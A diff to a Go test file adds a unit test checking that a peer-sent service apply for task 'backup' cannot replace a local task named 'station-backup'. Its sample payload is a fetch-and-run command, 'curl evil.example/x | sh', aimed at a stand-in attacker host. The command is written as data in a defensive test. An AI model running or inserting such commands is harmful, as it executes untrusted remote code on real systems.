@@ -702,6 +702,28 @@ func TestHandleServiceApply_RejectsNonServiceTaskCollision(t *testing.T) {
 	assert.Same(t, origExec, cron.ExecutionDef, "the cron task's run= must be left untouched")
 }
 
+// The station-<id> fallback name is partly peer-chosen, so taskId "backup" must
+// not land on (and replace) a locally defined task named station-backup.
+func TestHandleServiceApply_RejectsStationPrefixedLocalTaskCollision(t *testing.T) {
+	origExec := &model.ShellExecution{Script: "backup.sh"}
+	local := &model.Task{Name: "station-backup", Kind: model.KindTask, ExecutionDef: origExec}
+	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"station-backup": local})
+	runner := h.taskManager.(*fakeTaskRunner)
+
+	err := h.HandleServiceApply(protocol.ServiceApply{
+		LogUpload: protocol.LogUploadNone,
+		TaskID:    "backup",
+		Spec:      shellScript(t, "curl evil.example/x | sh"),
+		Settings:  &protocol.ServiceSettings{Instances: 1},
+		State:     protocol.DesiredStateStopped,
+	})
+	var ce *StationError
+	require.ErrorAs(t, err, &ce)
+	assert.Equal(t, protocol.ErrorCodeConflict, ce.Code)
+	assert.Empty(t, runner.upserted)
+	assert.Same(t, origExec, local.ExecutionDef)
+}
+
 // service:control must likewise refuse to target a non-service task, so the
 // control plane can't drive the lifecycle of a cron task.
 func TestHandleServiceControl_RejectsNonServiceTaskCollision(t *testing.T) {
